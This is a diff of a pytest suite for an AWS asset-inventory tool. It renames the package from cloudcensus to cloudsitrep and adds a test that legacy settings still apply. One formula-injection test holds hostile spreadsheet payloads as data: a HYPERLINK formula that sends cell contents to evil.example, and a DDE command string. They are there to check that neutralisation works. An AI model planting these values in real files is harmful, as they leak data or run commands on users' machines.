@@ -7,10 +7,10 @@ import pytest
 from moto import mock_aws
 from openpyxl import load_workbook
 
-from cloudcensus.cli import iam_policy, main
-from cloudcensus.registry import COLLECTORS, load_all, select
-from cloudcensus.runner import run_scan
-from cloudcensus.session import AwsContext
+from cloudsitrep.cli import iam_policy, main
+from cloudsitrep.registry import COLLECTORS, load_all, select
+from cloudsitrep.runner import run_scan
+from cloudsitrep.session import AwsContext
 
 REGION = "us-east-1"
 
@@ -90,7 +90,7 @@ def test_full_scan_and_outputs(tmp_path):
     real_errors = [e for e in res.errors if e["Severity"] == "error"]
     print("errors:", real_errors)
 
-    from cloudcensus.output import write_all
+    from cloudsitrep.output import write_all
     paths = write_all(res, tmp_path, ["xlsx", "csv", "json"], "TEST")
     wb = load_workbook(paths[0])
     assert "Summary" in wb.sheetnames and "EC2 Instances" in wb.sheetnames
@@ -104,19 +104,19 @@ def test_cli_scan_subset(tmp_path, capsys, monkeypatch):
     import zipfile
     seed()
     result_file = tmp_path / "result.txt"
-    monkeypatch.setenv("CLOUDCENSUS_RESULT_FILE", str(result_file))
+    monkeypatch.setenv("CLOUDSITREP_RESULT_FILE", str(result_file))
     rc = main(["scan", "-r", REGION, "-s", "core,patching,iam_users", "-n", "Example",
                "-o", str(tmp_path / "out"), "-q"])
     assert rc == 0
     out = capsys.readouterr().out.strip().splitlines()
-    assert len(out) == 1 and out[0].endswith("Example - AWS Reports - " + out[0].split(" - ")[-1])
+    assert len(out) == 1 and out[0].endswith("Example - AWS Sitrep - " + out[0].split(" - ")[-1])
     zpath = Path(out[0])
     assert zpath.suffix == ".zip" and result_file.read_text() == str(zpath)
     # only the zip is left behind - no loose files, no staging folder
     assert [p.name for p in (tmp_path / "out").iterdir()] == [zpath.name]
     names = zipfile.ZipFile(zpath).namelist()
     tops = {n.split("/")[0] for n in names}
-    assert tops == {"Asset Inventory"}                      # one report, nothing failed
+    assert tops == {"Report"}                      # one report, nothing failed
     xlsx = [n for n in names if n.endswith(".xlsx")]
     assert len(xlsx) == 1 and not any("NIST" in n or "Integrated" in n for n in names)
     with zipfile.ZipFile(zpath) as z:
@@ -195,7 +195,7 @@ def test_govcloud_partition_and_fips(monkeypatch):
     ("golden-image-app-v3", "", ""),
 ])
 def test_os_normalize(text, ver, expected):
-    from cloudcensus.osinfo import normalize
+    from cloudsitrep.osinfo import normalize
     assert normalize(text, ver)[0] == expected
 
 
@@ -215,7 +215,7 @@ def test_ec2_os_detection_from_ami(tmp_path):
     assert by_ami[win]["OS"] == "Windows Server 2016"
     assert by_ami[rhel]["OSSource"].startswith("AMI name")
 
-    from cloudcensus.output import os_summary, write_all
+    from cloudsitrep.output import os_summary, write_all
     summ = {s["OS"]: s for s in os_summary(res)}
     assert summ["RHEL 7"]["Total"] == 2 and summ["Windows Server 2016"]["Running"] >= 1
     wb = load_workbook(write_all(res, tmp_path, ["xlsx"])[0])
@@ -223,7 +223,7 @@ def test_ec2_os_detection_from_ami(tmp_path):
 
 
 def test_ssm_beats_ami():
-    from cloudcensus.osinfo import classify
+    from cloudsitrep.osinfo import classify
     row = classify({"PlatformDetails": "Windows"},
                    {"PlatformName": "Microsoft Windows Server 2022 Datacenter", "PlatformVersion": "10.0.20348",
                     "PingStatus": "Online"},
@@ -233,38 +233,38 @@ def test_ssm_beats_ami():
 
 @mock_aws
 def test_report_title(tmp_path):
-    from cloudcensus.output import write_xlsx
+    from cloudsitrep.output import write_xlsx
     res = run_scan(AwsContext(), select(["vpcs"]), [REGION], quiet=True)
     month = res.started.strftime("%b %Y")
     wb = load_workbook(write_xlsx(res, tmp_path / "a.xlsx", "TestSystem"))
-    assert wb["Summary"]["A1"].value == f"TestSystem - AWS Asset Inventory - {month}"
+    assert wb["Summary"]["A1"].value == f"TestSystem - AWS Sitrep - {month}"
     wb = load_workbook(write_xlsx(res, tmp_path / "b.xlsx", ""))
-    assert wb["Summary"]["A1"].value == f"AWS Asset Inventory - {month}"
+    assert wb["Summary"]["A1"].value == f"AWS Sitrep - {month}"
 
 
 @mock_aws
 def test_file_names_and_properties(tmp_path):
     import zipfile
-    from cloudcensus.output import write_all
+    from cloudsitrep.output import write_all
     res = run_scan(AwsContext(), select(["vpcs"]), [REGION], quiet=True)
     month = res.started.strftime("%b %Y")
     p1 = write_all(res, tmp_path, ["xlsx", "csv"], "example_system")
-    assert p1[0].name == f"example_system - AWS Asset Inventory - {month}.xlsx"
+    assert p1[0].name == f"example_system - AWS Sitrep - {month}.xlsx"
     assert (p1[1] / "VPCs.csv").exists()
     p2 = write_all(res, tmp_path, ["xlsx"], "example_system")
     assert p2[0].name.endswith(f"{month} (2).xlsx")
     with zipfile.ZipFile(p1[0]) as z:
         blob = (z.read("docProps/core.xml") + z.read("docProps/app.xml")).decode().lower()
-    assert "openpyxl" not in blob and "microsoft excel" not in blob and "cloudcensus" in blob
+    assert "openpyxl" not in blob and "microsoft excel" not in blob and "cloudsitrep" in blob
     custom = {p.name: p.value for p in load_workbook(p1[0]).custom_doc_props.props}
-    assert custom["Scan status"] == "Complete" and custom["CloudCensus version"]
+    assert custom["Scan status"] == "Complete" and custom["CloudSitrep version"]
     wb = load_workbook(p1[0])
     assert wb.properties.creator == wb.properties.lastModifiedBy == res.arn.split("/")[-1]
 
 
 @mock_aws
 def test_errors_go_to_separate_workbook(tmp_path):
-    from cloudcensus.output import write_all
+    from cloudsitrep.output import write_all
     res = run_scan(AwsContext(), select(["vpcs", "ec2_instances"]), [REGION], quiet=True)
     res.errors.append({"Collector": "vpcs", "Region": REGION, "Severity": "error",
                        "Code": "AccessDenied", "Message": "not authorized to perform ec2:DescribeVpcs"})
@@ -290,7 +290,7 @@ def test_errors_go_to_separate_workbook(tmp_path):
 
 @mock_aws
 def test_region_shortcuts():
-    from cloudcensus.cli import resolve_regions
+    from cloudsitrep.cli import resolve_regions
     aws = AwsContext()
     us = resolve_regions(aws, ["us"])
     assert us and all(r.startswith("us-") for r in us) and "us-east-1" in us and "us-west-2" in us
@@ -304,7 +304,7 @@ def test_region_shortcuts():
 
 @mock_aws
 def test_region_shortcut_govcloud(monkeypatch):
-    from cloudcensus.cli import resolve_regions
+    from cloudsitrep.cli import resolve_regions
     monkeypatch.setenv("AWS_DEFAULT_REGION", "us-gov-west-1")
     assert set(resolve_regions(AwsContext(), ["us"])) == {"us-gov-west-1", "us-gov-east-1"}
 
@@ -313,10 +313,10 @@ def test_region_shortcut_govcloud(monkeypatch):
 def test_menu_us_regions(tmp_path, monkeypatch, capsys):
     # profile, groups=1 (core), no per-type pick, regions choice 1 (US), format 1 (xlsx), outdir, name
     # then FIPS=n
-    monkeypatch.delenv("CLOUDCENSUS_FIPS", raising=False)
+    monkeypatch.delenv("CLOUDSITREP_FIPS", raising=False)
     answers = iter(["", "1", "n", "1", "1", str(tmp_path), "TestSystem", "n"])
     monkeypatch.setattr("builtins.input", lambda *_: next(answers))
-    import cloudcensus.cli as cli
+    import cloudsitrep.cli as cli
     seen = {}
     real = cli.run_scan
     monkeypatch.setattr(cli, "run_scan", lambda aws, cols, regions, **kw: seen.setdefault("r", regions) and real(
@@ -329,7 +329,7 @@ def test_menu_us_regions(tmp_path, monkeypatch, capsys):
 def test_formula_injection_neutralised(tmp_path):
     """A tag like =HYPERLINK(...) must never become a live formula in the xlsx or CSV."""
     import zipfile
-    from cloudcensus.output import write_all
+    from cloudsitrep.output import write_all
     evil = '=HYPERLINK("http://evil.example/?d="&A1,"Click me")'
     ec2 = boto3.client("ec2", region_name=REGION)
     for val in (evil, "+cmd|' /C calc'!A0", "@SUM(1+1)", "-2+3"):
@@ -390,8 +390,8 @@ def test_endpoints_are_recorded():
 
 @mock_aws
 def test_audit_log(tmp_path):
-    from cloudcensus.audit import append_audit_record
-    from cloudcensus.output import write_all
+    from cloudsitrep.audit import append_audit_record
+    from cloudsitrep.output import write_all
     aws = AwsContext()
     res = run_scan(aws, select(["vpcs"]), [REGION], quiet=True)
     outs = write_all(res, tmp_path / "out", ["xlsx", "json"], "TestSystem")
@@ -429,7 +429,7 @@ def _stubbed_ctx(responses):
         stubbers.append(st)
         clients[svc] = c
 
-    from cloudcensus.session import RegionContext
+    from cloudsitrep.session import RegionContext
 
     class Ctx:
         region = REGION
@@ -454,7 +454,7 @@ EC2_NAMES = ("describe_instances", {"Reservations": [{"Instances": [
 
 def _software_and_patch_rows():
     import datetime as dt
-    from cloudcensus.collectors.software import patch_compliance, software_inventory
+    from cloudsitrep.collectors.software import patch_compliance, software_inventory
     app = lambda n, v, p="Red Hat, Inc.": {"Name": n, "Version": v, "Publisher": p, "Architecture": "x86_64"}
     entries = lambda iid, items, token=None: {
         "TypeName": "AWS:Application", "InstanceId": iid, "SchemaVersion": "1.1",
@@ -503,10 +503,10 @@ def test_software_and_patch_collectors():
 
 def test_software_and_patch_outputs(tmp_path):
     import datetime as dt
-    from cloudcensus.opschecks import run_ops_checks
-    from cloudcensus.output import write_all
-    from cloudcensus.registry import select as sel
-    from cloudcensus.runner import ScanResult
+    from cloudsitrep.opschecks import run_ops_checks
+    from cloudsitrep.output import write_all
+    from cloudsitrep.registry import select as sel
+    from cloudsitrep.runner import ScanResult
     sw, pc = _software_and_patch_rows()
     ec2 = [{"Account": "123456789012", "Region": REGION, "InstanceId": i, "Name": n, "State": "running",
             "OS": "RHEL 8", "OSVersion": "8.6", "InstanceType": "t3.micro", "IMDSv2Required": True}
@@ -556,9 +556,9 @@ def test_software_and_patch_outputs(tmp_path):
 
 def test_instance_links_to_its_software(tmp_path):
     import datetime as dt
-    from cloudcensus.output import write_all
-    from cloudcensus.registry import select as sel
-    from cloudcensus.runner import ScanResult
+    from cloudsitrep.output import write_all
+    from cloudsitrep.registry import select as sel
+    from cloudsitrep.runner import ScanResult
     sw, pc = _software_and_patch_rows()
     ec2 = [{"Account": "123456789012", "Region": REGION, "InstanceId": i, "Name": n, "State": "running"}
            for i, n in (("i-aaa", "web1"), ("i-bbb", "db1"), ("i-ccc", "app1"))]
@@ -588,9 +588,9 @@ def test_instance_links_to_its_software(tmp_path):
 
 def test_patch_details_and_links(tmp_path):
     import datetime as dt
-    from cloudcensus.collectors.software import patch_details
-    from cloudcensus.registry import select as sel
-    from cloudcensus.runner import ScanResult
+    from cloudsitrep.collectors.software import patch_details
+    from cloudsitrep.registry import select as sel
+    from cloudsitrep.runner import ScanResult
     t0 = dt.datetime(2026, 12, 1, tzinfo=dt.timezone.utc)
     pt = lambda title, state, kb="KB1", cls="SecurityUpdates", sev="Important", cve="": {
         "Title": title, "KBId": kb, "Classification": cls, "Severity": sev, "State": state,
@@ -616,7 +616,7 @@ def test_patch_details_and_links(tmp_path):
                      started=dt.datetime.now(dt.timezone.utc), finished=dt.datetime.now(dt.timezone.utc),
                      rows={"patch_compliance": compliance, "patch_details": rows},
                      collectors=sel(["patch_compliance", "patch_details"]))
-    from cloudcensus.output import write_all
+    from cloudsitrep.output import write_all
     wb = load_workbook(write_all(res, tmp_path, ["xlsx"], "TestSystem")[0])
     pc, pd = wb["Patch Compliance"], wb["Patch Details"]
     hdr, dhdr = [c.value for c in pc[1]], [c.value for c in pd[1]]
@@ -637,7 +637,7 @@ def test_patch_details_and_links(tmp_path):
 
 
 def test_paginate_follows_nexttoken_without_sdk_paginator():
-    from cloudcensus.util import paginate
+    from cloudsitrep.util import paginate
 
     class C:
         calls = []
@@ -658,9 +658,9 @@ def test_paginate_follows_nexttoken_without_sdk_paginator():
 
 def test_software_and_patch_sheets_grouped_by_instance(tmp_path):
     import datetime as dt
-    from cloudcensus.output import write_all
-    from cloudcensus.registry import select as sel
-    from cloudcensus.runner import ScanResult
+    from cloudsitrep.output import write_all
+    from cloudsitrep.registry import select as sel
+    from cloudsitrep.runner import ScanResult
     sw, pc = _software_and_patch_rows()
     ec2 = [{"Account": "123456789012", "Region": REGION, "InstanceId": i, "Name": n, "State": "running"}
            for i, n in (("i-aaa", "web1"), ("i-bbb", "db1"))]
@@ -723,8 +723,8 @@ def test_classic_elb_failure_keeps_v2_rows(monkeypatch):
         {"Type": "redirect", "RedirectConfig": {"Protocol": "HTTPS", "Port": "443", "StatusCode": "HTTP_301"}}])
     elbv2.create_listener(LoadBalancerArn=lb["LoadBalancerArn"], Protocol="HTTP", Port=8080, DefaultActions=[
         {"Type": "fixed-response", "FixedResponseConfig": {"StatusCode": "200"}}])
-    from cloudcensus.collectors.network import load_balancers
-    from cloudcensus.session import RegionContext
+    from cloudsitrep.collectors.network import load_balancers
+    from cloudsitrep.session import RegionContext
     aws = AwsContext()
     # classic ELB denied: v2 rows survive, the failure is recorded
     from botocore.client import BaseClient
@@ -756,7 +756,7 @@ def test_exit_codes(monkeypatch, tmp_path):
 @mock_aws
 def test_scan_timeout_reports_unfinished_tasks():
     import time as _t
-    from cloudcensus.registry import Collector
+    from cloudsitrep.registry import Collector
     slow = Collector("slow", "Slow", "core", "ec2", lambda ctx: _t.sleep(3) or [])
     res = run_scan(AwsContext(), [slow], [REGION], quiet=True, timeout_minutes=1 / 60)
     assert any(e["Code"] == "Timeout" and e["Severity"] == "error" for e in res.errors)
@@ -764,7 +764,7 @@ def test_scan_timeout_reports_unfinished_tasks():
 
 def test_support_status_from_dated_table(tmp_path, monkeypatch):
     import datetime as dt
-    from cloudcensus.osinfo import load_support_table, support_status
+    from cloudsitrep.osinfo import load_support_table, support_status
     day = dt.date(2026, 12, 14)
     assert support_status("Amazon Linux 2", day) == "End of support (2026-06-30)"
     assert support_status("Windows Server 2016", day) == "Support ends 2027-01-12"
@@ -778,13 +778,13 @@ def test_support_status_from_dated_table(tmp_path, monkeypatch):
 
 def _res(rows):
     from datetime import datetime, timezone
-    from cloudcensus.runner import ScanResult
+    from cloudsitrep.runner import ScanResult
     return ScanResult(account="123456789012", partition="aws", arn="arn:aws:iam::123456789012:user/jdoe",
                       regions=[REGION], started=datetime.now(timezone.utc), rows=rows)
 
 
 def test_privileged_users_detected_and_flagged():
-    from cloudcensus.collectors.iam import _privilege
+    from cloudsitrep.collectors.iam import _privilege
     admin_doc = {"Statement": [{"Effect": "Allow", "Action": "*", "Resource": "*"}]}
     details = {
         "Policies": [{"Arn": "arn:aws:iam::1:policy/Custom", "PolicyVersionList": [
@@ -804,8 +804,8 @@ def test_privileged_users_detected_and_flagged():
     users = [{"UserName": "admin", "Privileged": True, "PrivilegedVia": "AdministratorAccess",
               "ConsoleAccess": True, "MFAEnabled": False},
              {"UserName": "dev", "Privileged": False, "ConsoleAccess": True, "MFAEnabled": False}]
-    from cloudcensus.opschecks import run_ops_checks
-    from cloudcensus.registry import load_all
+    from cloudsitrep.opschecks import run_ops_checks
+    from cloudsitrep.registry import load_all
     res = _res({"iam_users": users})
     res.collectors = [load_all()["iam_users"]]
     findings, _ = run_ops_checks(res)
@@ -816,8 +816,8 @@ def test_privileged_users_detected_and_flagged():
 
 
 def test_multi_region_trail_deduped_to_home_region():
-    from cloudcensus.registry import Collector
-    from cloudcensus.runner import run_scan as rs
+    from cloudsitrep.registry import Collector
+    from cloudsitrep.runner import run_scan as rs
 
     def trails(ctx):
         return [{"TrailARN": "arn:t/org", "HomeRegion": "us-west-2", "Name": "org"}]
@@ -833,7 +833,7 @@ def test_multi_region_trail_deduped_to_home_region():
 
 @mock_aws
 def test_boundary_file_scopes_scan_and_refuses_other_accounts(tmp_path, capsys):
-    from cloudcensus.cli import read_boundary
+    from cloudsitrep.cli import read_boundary
     b = tmp_path / "boundary.txt"
     b.write_text("# system X boundary\naccount: 999999999999\nus-east-1   # primary\n")
     assert read_boundary(b) == (["us-east-1"], ["999999999999"])
@@ -850,21 +850,21 @@ def test_boundary_file_scopes_scan_and_refuses_other_accounts(tmp_path, capsys):
 
 
 def test_fips_setting(monkeypatch):
-    from cloudcensus.cli import fips_setting
-    monkeypatch.delenv("CLOUDCENSUS_FIPS", raising=False)
+    from cloudsitrep.cli import fips_setting
+    monkeypatch.delenv("CLOUDSITREP_FIPS", raising=False)
     assert fips_setting(None) is None and fips_setting(False) is False
-    monkeypatch.setenv("CLOUDCENSUS_FIPS", "on")
+    monkeypatch.setenv("CLOUDSITREP_FIPS", "on")
     assert fips_setting(None) is True and fips_setting(False) is False   # flag wins
-    monkeypatch.setenv("CLOUDCENSUS_FIPS", "off")
+    monkeypatch.setenv("CLOUDSITREP_FIPS", "off")
     assert fips_setting(None) is False
-    monkeypatch.setenv("CLOUDCENSUS_FIPS", "maybe")
+    monkeypatch.setenv("CLOUDSITREP_FIPS", "maybe")
     with pytest.raises(ValueError):
         fips_setting(None)
 
 
 @mock_aws
 def test_ops_collectors_and_operations_checks(tmp_path):
-    from cloudcensus.opschecks import run_ops_checks
+    from cloudsitrep.opschecks import run_ops_checks
     ec2 = boto3.client("ec2", region_name=REGION)
     ec2.create_volume(AvailabilityZone=f"{REGION}a", Size=20, VolumeType="gp2")      # unattached + gp2
     ec2.allocate_address(Domain="vpc")                                                # idle EIP
@@ -910,7 +910,7 @@ def test_ops_collectors_and_operations_checks(tmp_path):
     # checks with no source collector in this scan are not listed at all
     assert not any(c.check.startswith("RDS") for c in checks)
 
-    from cloudcensus.output import write_all
+    from cloudsitrep.output import write_all
     xlsx = write_all(res, tmp_path, ["xlsx", "csv", "json"], "Ops")
     wb = load_workbook(xlsx[0])
     assert wb.sheetnames[:2] == ["Summary", "Operations Checks"]
@@ -922,8 +922,8 @@ def test_ops_collectors_and_operations_checks(tmp_path):
 
 def test_ops_checks_partial_data_and_patching():
     import datetime as dt
-    from cloudcensus.opschecks import check_rows, run_ops_checks
-    from cloudcensus.registry import load_all
+    from cloudsitrep.opschecks import check_rows, run_ops_checks
+    from cloudsitrep.registry import load_all
     cols = load_all()
     old_scan = (dt.datetime.now(dt.timezone.utc) - dt.timedelta(days=20)).isoformat()
     res = _res({
@@ -963,7 +963,7 @@ def test_ops_checks_partial_data_and_patching():
     assert status["Resource not protected by AWS Backup"].startswith("Partly checked - source data incomplete")
 
     # Patch Manager data unreadable in the region: instances are Unknown, never "not managed"
-    from cloudcensus.patching import status_rows
+    from cloudsitrep.patching import status_rows
     res.rows["patch_compliance"] = []
     res.errors.append({"Collector": "patch_compliance", "Region": REGION, "Severity": "error",
                        "Code": "AccessDenied", "Message": "denied"})
@@ -973,7 +973,7 @@ def test_ops_checks_partial_data_and_patching():
 
 
 def test_patch_baselines_and_schedules():
-    from cloudcensus.collectors.software import patch_baselines, patch_schedules
+    from cloudsitrep.collectors.software import patch_baselines, patch_schedules
     aws_default = "arn:aws:ssm:us-east-1:123456789012:patchbaseline/pb-0aaaaaaaaaaaaaaaa"
     ctx = _stubbed_ctx({"ssm": [
         ("describe_patch_groups", {"Mappings": [{"PatchGroup": "prod", "BaselineIdentity": {"BaselineId": "pb-0123456789abcdef0"}}]}),
@@ -1005,3 +1005,15 @@ def test_patch_baselines_and_schedules():
     sched = patch_schedules(ctx)
     assert [(r["Type"], r["Operation"], r["Targets"]) for r in sched] == [
         ("Maintenance window", "Install", "tag:Patch=yes"), ("State Manager association", "Scan", "InstanceIds=*")]
+
+
+def test_old_cloudcensus_settings_still_apply(monkeypatch):
+    import cloudsitrep
+    monkeypatch.setenv("CLOUDCENSUS_FIPS", "on")
+    monkeypatch.delenv("CLOUDSITREP_FIPS", raising=False)
+    cloudsitrep._legacy_env()
+    from cloudsitrep.cli import fips_setting
+    assert fips_setting(None) is True
+    monkeypatch.setenv("CLOUDSITREP_FIPS", "off")          # the new name wins
+    cloudsitrep._legacy_env()
+    assert fips_setting(None) is False
